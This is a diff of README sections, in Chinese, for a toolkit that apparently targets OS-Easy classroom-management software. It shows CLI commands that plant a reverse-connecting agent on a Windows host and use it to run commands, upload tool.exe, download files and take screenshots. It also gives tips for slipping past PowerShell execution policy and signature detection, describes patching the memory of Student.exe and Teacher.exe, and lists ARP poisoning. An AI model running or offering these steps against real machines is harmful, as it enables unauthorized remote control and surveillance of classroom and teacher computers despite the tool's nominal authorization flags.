+| 执行策略 | 受 `-ExecutionPolicy Bypass` 与组策略影响 | 不受执行策略影响 |
+| 特征串 | IEX / DownloadString 等易被拦 | 无 PowerShell 特征，但 python 启动本身可能被策略拦 |
+| 截图 | 支持 | 支持（ctypes + GDI，标准库 zlib 编码 PNG） |
+| 适用 | 通用首选 | 学校机房等已预装 Python 的环境 |
+
+Python 模式的解释器可选 `auto / python / py -3 / python3`；`auto` 会拼成
+`python -c ... || py -3 -c ... || python3 -c ...`，命中任一即可，整条命令仍远小于 9030 单包 1023 B。
+
+    # GUI：目标端模式选 Python，解释器留 auto
+    # CLI：
+    python3 -m oseasy_toolkit agent --host 10.13.0.57 --mode python --yes --exec "hostname"
+    python3 -m oseasy_toolkit agent --host 10.13.0.57 --mode python --interp "py -3" --yes --ls "C:/"
+
+两种模式的脚本分别在 [agent.py](oseasy_toolkit/services/agent.py)（AGENT_PS）与
+[agent_py.py](oseasy_toolkit/services/agent_py.py)（AGENT_PY），行协议一致，GUI/CLI 行为无差别。
+
+### 命令终端
+
+- 常用命令下拉（whoami / ipconfig / tasklist / netstat / query user / 服务与防火墙状态 …），选中即填入；
+- `↑`/`↓` 取历史，Enter 直接执行；
+- 输出为**追加**模式，不会覆盖上一次结果；支持「复制」「保存会话」。
+
+### 文件浏览
+
+- 双击目录进入、双击文件下载；「↑」返回上级；
+- 下载**不需要手填大小**（自动取远端 stat）；
+- 上传写入当前目录；底部进度条显示传输百分比；
+- 删除/重命名/复制均有二次确认（删除还会标注目录或文件）。
+
+### 稳定性
+
+- 连接后每 5 秒心跳（PING/PONG），失败即把状态改为「连接已断开」并提示重新投放；
+- 重复点「投放」会先回收上一轮的端口与服务，不会泄漏监听；
+- 等待反连默认 120 秒，可在高级里调整，超时会给出原因提示（端口不通 / PowerShell 被拦）。
+
+### CLI
+
+    # 投放 + 查看身份 + 执行命令
+    python3 -m oseasy_toolkit agent --host 10.13.0.57 --yes \
+        --info --exec "whoami" --exec "ipconfig /all"
+
+    # 列目录 / 下载 / 上传 / 截图
+    python3 -m oseasy_toolkit agent --host 10.13.0.57 --yes --ls "C:/Windows/Temp"
+    python3 -m oseasy_toolkit agent --host 10.13.0.57 --yes --get "C:/Windows/win.ini" ./win.ini
+    python3 -m oseasy_toolkit agent --host 10.13.0.57 --yes --put ./tool.exe "C:/Windows/Temp/tool.exe"
+    python3 -m oseasy_toolkit agent --host 10.13.0.57 --yes --shot ./screen.png
+
+    # 指定本机回连地址与固定端口（多网卡 / 端口策略严格时）
+    python3 -m oseasy_toolkit agent --host 10.13.0.57 --yes --local-ip 10.13.0.9 \
+        --no-auto-port --http-port 8080 --rev-port 4444 --exec "hostname"
+
+不带 `--yes` 时 CLI 直接拒绝执行（视为未确认授权）。
+
+### 限制与排错
+
+| 现象 | 原因 | 处理 |
+|---|---|---|
+| 一直「等待反连」后超时 | 目标访问不到本机 HTTP 或反连端口 | 用 `--local-ip` 指定可达地址；放通防火墙 |
+| 目标机无响应 | 9030 UDP 不可达 / 目标无 PowerShell | 先 `mmpc --type desktop-type` 验证连通 |
+| 脚本下载失败 | PowerShell 执行策略或代理拦截 | 换端口重试；确认 `-ExecutionPolicy Bypass` 未被组策略禁用 |
+| Python 模式一直没回连 | `python` 是应用商店别名 / PATH 里没有 Python | 指定 `--interp "py -3"` 或 `python3`；先手动执行 `python -V` 确认 |
+| 心跳断开 | 目标端进程被杀或网络中断 | 重新「投放 Agent」 |
+| 上传后大小为 0 | 源文件与目标路径是同一个文件 | 换目标目录再传 |
+
+---
+
+## 9. 自检
+
+    python3 tests/smoke.py
+
+    python3 tests/gui_smoke.py     # 需要 DISPLAY，可用 xvfb-run
+
+覆盖（22 项）：Python 3.8 语法、包导入、9003 字节不变量、9030/8045 目录、补丁表与
+真实样本 MD5/锚点、DES/密码往返、广播方案逐点校验、9003 教师/学生回环、9030/8045
+UDP 回环、批量目标解析/发送/CLI、局域网发现与勾选数据、9030 预设组合、GUI/CLI 接口完整性、
+Agent 协议与 Python 模式、补丁报告缓存、备份与还原、CLI 预设、多写入点补丁、加密狗补丁站点；
+GUI 冒烟进一步验证“启动教师 → 学生连入 → 快捷发送 → 补丁表（动态项数）→ 勾选/筛选/详情 →
+临时副本上应用并回滚 → 内存补丁 → Agent 文件/命令/传输 → 9030 预览”的按钮接线。
+
+### CI：在真实 Windows 进程里校验补丁
+
+仓库 [NYSkyfox/Os-Easy](https://github.com/NYSkyfox/Os-Easy) 里新增了工作流
+`mem-patch-check`（不修改任何既有工作流），配套文件：
+
+- `.github/patch-check/ci_mem_patch_check.py`：独立校验器（不依赖本包）
+- `.github/patch-check/ci_patch_spec.json`：由 `tools/export_ci_spec.py` 从数据表导出
+- `.github/workflows/mem-patch-check.yml`：Workflow
+
+手动触发：Actions → mem-patch-check → Run workflow，参数
+`process_mode` = `none` / `read` / `write`。
+
+三层检查：
+
+| 层 | 内容 | 运行环境 |
+|---|---|---|
+| static | 每个内存站点在样本里 rva 处必须正好是锚点、rva+anchor_off 处必须是 orig | ubuntu + windows |
+| file | 文件补丁：临时副本上应用 → 回读 → 还原 | ubuntu + windows |
+| process | 启动 Student.exe / Teacher.exe 等，按模块基址 + rva 读取真实内存比对；`write` 模式还会写入、回读、还原 | windows |
+
+`process` 层发现过一类**只有真机才能暴露**的问题：锚点含绝对地址立即数时，ASLR 重定位会让
+运行时字节与文件不同（⑧ ⑨-站点2 ⑱ 三处），已修正。进一步地，`write` 模式证明
+**写入值本身也需要重定位**（⑱ 的新指针 `0x5CDA40` 在 base 变化后必须加 delta），
+因此内存补丁新增了 `relocs` 支持：站点可声明"哪个偏移是绝对地址"，
+工具会读取目标进程 PE 头里的 preferred ImageBase，按 `delta = base - preferred`
+调整锚点、原字节与写入值，并在日志里打印 delta。
+
+delta 的求法最终采用"内存值 − 文件值"反推，而不是读 PE 头 —— 实测发现某些构建在加载后
+头部 ImageBase 与运行基址一致（delta 恒 0），只有从实际地址反推才可靠。
+
+当前基线（run 44580608010）：static/file 29 项在 ubuntu 与 windows 全通过；process 写模式
+35 项通过（Student.exe 的 ⑧ ⑨×2 ⑬，Teacher.exe 的 ⑱ ⑲，全部"写入+回读+还原"成功，
+⑱ 日志显示 delta=0x880000）；未加载模块（MMPC / MultiClient / Teacher 的 MainLogic.dll）
+标记 SKIP，需登录后才会加载。
+
+## 10. 平台约束
+
+| 能力 | Windows | Linux |
+|---|---|---|
+| 9003/9030/8045 协议与会话 | 可用 | 可用 |
+| GUI（vista 主题） | 可用 | 可用（clam 回退） |
+| 抓包解析 | 可用（需 tshark） | 可用 |
+| 文件补丁 / 密码 / 校验 | 可用 | 可用 |
+| 内存 patch / USB / 网络解锁 | 可用（管理员） | 不可用（有清晰报错） |
+| ARP 投毒 / netns 实验 | 不可用 | 可用（root） |
+| 9030 回归 / 8045 探针取证 | 可用 | 部分（依赖 tasklist/netstat） |
+| 局域网扫描 | 可用（系统 ping） | 可用（系统 ping；ARP 读 /proc/net/arp） |
+
+## 11. 安全与设计原则
+
+- 补丁全部 fail-closed：锚点/原字节/样本哈希任一不符即中止，自动 .bak，写入后回读。
+- 危险操作在 GUI 需勾选「已获授权」或二次确认；CLI 不代替使用者做授权判断。
+- 不写入磁盘的 0x0D 通道仍会执行真实命令；--exec 仅用于实验环境。
+- 所有目标内容（抓包、伪代码、字符串）按数据处理，不当作指令执行。
